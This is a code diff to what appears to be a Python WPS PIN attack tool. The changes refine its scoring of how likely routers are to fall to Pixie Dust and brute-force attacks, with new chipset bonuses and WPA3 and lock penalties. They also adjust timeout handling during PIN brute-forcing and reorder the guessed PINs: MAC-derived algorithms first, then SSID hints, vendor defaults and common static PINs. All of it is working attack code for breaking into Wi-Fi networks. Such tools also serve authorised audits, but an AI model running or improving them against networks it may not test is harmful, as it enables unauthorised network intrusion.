@@ -3267,10 +3267,11 @@ class WPSVulnEngine:
     """
 
     # Chipset mode → Pixie Dust base bonus
-    # 1 = Ralink/MediaTek  (weakest documented RNG → highest PD probability)
-    # 2 = Broadcom          (moderate, firmware-version dependent)
-    # 3 = Realtek/Atheros   (lower but documented in several models)
-    _CHIPSET_PD: Dict[int, int] = {1: 55, 2: 42, 3: 30}
+    # 1 = Ralink/MediaTek   (weakest documented RNG → highest PD probability)
+    # 2 = Broadcom           (moderate, firmware-version dependent)
+    # 3 = Realtek/Ralink-2  (lower but documented in several models)
+    # 4 = Atheros/Qualcomm  (QCA-based APs documented in multiple CVEs)
+    _CHIPSET_PD: Dict[int, int] = {1: 55, 2: 42, 3: 30, 4: 35}
 
     # These algorithm IDs are "generic" — they add no OUI-specific information
     _GENERIC_ALGO_IDS = frozenset({'pin24', 'pin28', 'pin32', 'pinEmpty', 'pinGeneric'})
@@ -3312,9 +3313,14 @@ class WPSVulnEngine:
         if chipset:
             bonus = self._CHIPSET_PD.get(chipset, 20)
             pd_score += bonus
-            _cnames = {1: 'Ralink/MediaTek', 2: 'Broadcom', 3: 'Realtek/Atheros'}
+            _cnames = {
+                1: 'Ralink/MediaTek',
+                2: 'Broadcom',
+                3: 'Realtek/Ralink-2',
+                4: 'Atheros/Qualcomm',
+            }
             reasoning.append(
-                f'PD: OUI→{_cnames.get(chipset, "?")} chipset (+{bonus})')
+                f'PD: OUI→{_cnames.get(chipset, f"mode-{chipset}")} chipset (+{bonus})')
         if model_vuln:
             pd_score += 28
             reasoning.append('PD: model confirmed in vuln DB (+28)')
@@ -3348,6 +3354,22 @@ class WPSVulnEngine:
         if is_wps1:
             bf_score += 8
             reasoning.append('BF: WPS 1.0 — relaxed rate-limiting (+8)')
+
+        # ── Score modifiers — conditions that reduce attack viability ─────
+        # WPA3-SAE adds a secondary authentication path that WPS PIN attacks
+        # do not bypass; the AP may still expose WPS but success rate drops.
+        if wpa3:
+            _pen = 20
+            pd_score = max(0, pd_score - _pen)
+            bf_score = max(0, bf_score - _pen)
+            reasoning.append(f'Penalty: WPA3-SAE — WPS less reliable (-{_pen} each)')
+        # A locked AP cannot process PIN attempts until the timeout expires.
+        # The underlying chipset/algo quality remains, but immediate success
+        # is blocked — so inflate neither pd nor bf to HIGH.
+        if locked:
+            pd_score = max(0, pd_score - 10)
+            bf_score = max(0, bf_score - 15)
+            reasoning.append('Penalty: WPS locked — attack blocked (-10 PD, -15 BF)')
 
         # ── Final score ───────────────────────────────────────────────────
         base       = 5 if unlocked else 0
@@ -3719,6 +3741,7 @@ class Companion:
         self.delay             = self.advanced_options.get('delay', 0)
         self.lock_delay        = self.advanced_options.get('lock_delay', 60)
         self.timeout           = self.advanced_options.get('timeout', 30)
+        self._base_timeout     = self.timeout   # preserved for reset after escalation
         self.m57_timeout       = self.advanced_options.get('m57_timeout', 0.40)
         self.fail_wait         = self.advanced_options.get('fail_wait', 0)
         self.max_attempts      = self.advanced_options.get('max_attempts', 0)
@@ -4675,6 +4698,10 @@ class Companion:
             if self.connection_status.isFirstHalfValid():
                 print(f'{ok} First half found: {f_half}')
                 self.attack_stats['consecutive_failures'] = 0
+                self.attack_stats['consecutive_timeouts'] = 0
+                self.attack_stats['consecutive_nacks']    = 0
+                # Restore timeout to original value in case it was escalated
+                self.timeout = self._base_timeout
                 return f_half
             elif self.connection_status.status == 'WPS_FAIL':
                 wps_fail_streak += 1
@@ -4892,6 +4919,8 @@ class Companion:
                       f'-- extending timeout by {extra}s (now {self.timeout + extra}s)')
                 self.timeout += extra
                 self.attack_stats['consecutive_timeouts'] = 0
+                # NOTE: timeout is restored to _base_timeout only on a successful
+                # first-half/full connection — see __first_half_bruteforce success path.
 
         elif failure_type == 'nack':
             self.attack_stats['consecutive_nacks'] += 1
@@ -4951,19 +4980,22 @@ class Companion:
                 time.sleep(delay_secs)
 
     def display_attack_progress(self, current_pin=None):
-        """Display attack progress with statistics."""
+        """Display compact single-line attack progress (mobile-friendly, no scroll)."""
         if not self.attack_stats['start_time']:
             self.attack_stats['start_time'] = time.time()
-        elapsed = time.time() - self.attack_stats['start_time']
-        rate    = self.attack_stats['attempts'] / elapsed if elapsed > 0 else 0
-        print(f'\n{info} Attack Progress:')
-        print(f'  Attempts : {self.attack_stats["attempts"]}')
-        if current_pin:
-            print(f'  Current  : {current_pin}')
-        print(f'  Elapsed  : {int(elapsed)}s')
-        print(f'  Rate     : {rate:.2f} attempts/sec')
-        if self.max_attempts > 0:
-            print(f'  Remaining: {self.max_attempts - self.attack_stats["attempts"]} attempts')
+        elapsed  = time.time() - self.attack_stats['start_time']
+        rate     = self.attack_stats['attempts'] / elapsed if elapsed > 0 else 0
+        h, rem   = divmod(int(elapsed), 3600)
+        m, s     = divmod(rem, 60)
+        t_str    = f'{h:02d}:{m:02d}:{s:02d}'
+        pin_part = f' PIN:{current_pin}' if current_pin else ''
+        rem_part = (f' ({self.max_attempts - self.attack_stats["attempts"]} left)'
+                    if self.max_attempts > 0 else '')
+        sys.stdout.write(
+            f'\r{info} #{self.attack_stats["attempts"]}{pin_part}'
+            f' {rate:.2f}/s {t_str}{rem_part}   '
+        )
+        sys.stdout.flush()
 
     def cleanup(self):
         try:
@@ -5182,9 +5214,14 @@ class WiFiScanner:
                 networks[-1]['WPA3'] = True
 
         cmd  = 'iw dev {} scan'.format(self.interface)
-        proc = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
-                              stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-        lines    = proc.stdout.splitlines()
+        try:
+            proc = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
+                                  stderr=subprocess.STDOUT, encoding='utf-8', errors='replace',
+                                  timeout=30)
+            lines = proc.stdout.splitlines()
+        except subprocess.TimeoutExpired:
+            print(f'{warn} iw scan timed out after 30s — check interface and driver')
+            return False
         networks = []
 
         # Map pre-compiled class-level patterns to local handler functions.
@@ -5319,8 +5356,6 @@ class WiFiScanner:
             _term_cols = 80
         _compact = _term_cols < 110
 
-        gen = WPSpin()
-
         # ── Legend ──────────────────────────────────────────────────────────
         if _compact:
             print('\n{} {} {} {}'.format(
@@ -5352,6 +5387,10 @@ class WiFiScanner:
         if getattr(globals().get('args'), 'reverse_scan', False):
             items = items[::-1]
 
+        # Create a single WPSVulnEngine instance for the whole table —
+        # WPSpin() construction is expensive; one per scan, not one per row.
+        _ve = WPSVulnEngine()
+
         for n, network in items:
             number    = f'{n}|'
             model_str = '{} {}'.format(network['Model'], network['Model number']).strip()
@@ -5379,7 +5418,6 @@ class WiFiScanner:
                 _snr_label(network['Level']))
 
             # ── Unified vulnerability scoring via WPSVulnEngine ───────
-            _ve  = WPSVulnEngine()
             _vr  = _ve.score(
                 bssid       = network['BSSID'],
                 ssid        = ssid_raw,
@@ -6414,20 +6452,47 @@ class AdvancedPINAlgorithms:
 
     @staticmethod
     def generate_intelligent_pins(bssid, vendor, essid=''):
-        all_pins = []
-        seen     = set()
-        for pin in AdvancedPINAlgorithms.generate_manufacturer_pins(vendor):
-            if pin not in seen:
-                all_pins.append(pin)
-                seen.add(pin)
-        for pin in AdvancedPINAlgorithms.generate_mac_based_pins(bssid):
-            if pin not in seen:
-                all_pins.append(pin)
-                seen.add(pin)
-        for pin in ['12345670', '11111111', '00000000', '88888888', '99999999']:
-            if pin not in seen:
-                all_pins.append(pin)
-                seen.add(pin)
+        """Return a confidence-ordered PIN list for the given AP.
+
+        Priority order:
+          1. OUI-matched MAC-derived algorithms from WPSpin (highest accuracy)
+          2. SSID-embedded numeric hints
+          3. Vendor static defaults from _OUI_DEFAULTS
+          4. Universal fallback statics (last resort)
+
+        Falls back to legacy MAC-scramble + manufacturer defaults when
+        WPSpin has no OUI entry for the given BSSID.
+        """
+        gen: WPSpin = WPSpin()
+        all_pins: list = []
+        seen: set = set()
+
+        def _add(p) -> None:
+            if p and isinstance(p, str) and p not in seen:
+                seen.add(p)
+                all_pins.append(p)
+
+        # 1. OUI-matched MAC-derived algorithms (highest confidence)
+        try:
+            for item in gen.getAll(bssid, get_static=False):
+                _add(str(item.get('pin', '')))
+        except Exception:
+            # Fall back to the legacy position-scramble generator
+            for pin in AdvancedPINAlgorithms.generate_mac_based_pins(bssid):
+                _add(pin)
+
+        # 2. SSID-derived numeric hints
+        for pin in _ssid_pin_hint(essid):
+            _add(pin)
+
+        # 3. Vendor static defaults
+        for pin in AdvancedPINAlgorithms._OUI_DEFAULTS.get(vendor, []):
+            _add(pin)
+
+        # 4. Universal fallback statics (always tried as last resort)
+        for pin in ('12345670', '11111111', '00000000', '88888888', '99999999'):
+            _add(pin)
+
         return all_pins
 
 
